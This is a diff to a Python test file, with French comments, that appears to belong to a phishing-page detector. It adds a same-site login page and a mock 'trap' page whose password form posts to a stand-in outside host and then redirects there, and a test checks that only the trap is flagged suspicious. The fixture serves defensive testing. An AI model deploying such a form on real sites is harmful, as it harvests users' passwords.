@@ -147,6 +147,13 @@ document.getElementById("h").attachShadow({mode: "closed"}).innerHTML = "<p>veri
     # Le formulaire reste, le texte qui presse passe.
     "/alerte": ALERT, "/alerte-cadre": b"""<!doctype html><title>Cadre</title><p>Une page ordinaire, avec assez de mots.</p>
 <iframe src="/alerte"></iframe>""",
+    # Une vraie connexion, a l'adresse complete du site.
+    "/chez-soi": b"""<!doctype html><title>Connexion</title><p>Une page ordinaire, avec assez de mots.</p>
+<form id="f" method="post"><input type="password"></form><script>f.action = location.origin + "/p";</script>""",
+    # Un piege, qui finit sur le site ou il envoie la saisie.
+    "/chez-le-collecteur": b"""<!doctype html><title>Piege</title><p>Une page ordinaire, avec assez de mots.</p>
+<form action="http://ailleurs.test:9000/p" method="post"><input type="password"></form>
+<script>setTimeout(() => { location.href = "http://ailleurs.test:9000/calme"; }, 3000)</script>""",
     # Montré pendant un départ, une fois la page déjà lue.
     "/passe-depart": PASSING % b"document.getElementById('h')"
         + b"<script>setTimeout(() => { location.href = '/lente'; }, 2500)</script>",
@@ -189,7 +196,8 @@ _PATHS = ("/depart", "/tardive", "/refresh", "/minuteur", "/calme", "/dl/mise-a-
           "/passe-page", "/passe-ombre", "/passe-cadre", "/passe-depart", "/passe-ailleurs",
           "/bref-vide", "/bref-cadre", "/bref-cadre-ombre", "/alerte", "/alerte-cadre",
           "/js-popup", "/js-popup-cadre", "/js-popup-ecrite", "/js-popup-ailleurs", "/js-popup-dessous",
-          "/js-popup-texte", "/js-popup-vide", "/js-popup-longue", "/js-popup-tiers", "/js-popup-coupee")
+          "/js-popup-texte", "/js-popup-vide", "/js-popup-longue", "/js-popup-tiers", "/js-popup-coupee",
+          "/chez-soi", "/chez-le-collecteur")
 
 
 @pytest.fixture(scope="module")
@@ -247,6 +255,12 @@ def test_late_redirect_is_followed(captures, page):
     assert [_path(u) for u in r["dom"]["redirect_chain"]] == [page, "/connexion"]
     assert "http://tardif.test/p" in [f["action"] for f in r["dom"]["forms"]]
     assert "final" in [s["phase"] for s in r["screenshots"]]   # le faux login est MONTRÉ
+
+
+def test_a_form_is_external_only_when_it_leaves_the_site_that_shows_it(captures):
+    at_home, trap = captures["/chez-soi"], captures["/chez-le-collecteur"]
+    assert at_home["verdict"] == "benign" and any(f["action"].endswith(":9000/p") for f in at_home["dom"]["forms"])
+    assert trap["verdict"] == "suspicious" and trap["dom"]["final_url"] == "http://ailleurs.test:9000/calme"
 
 
 def test_delayed_requests_are_seen(captures):
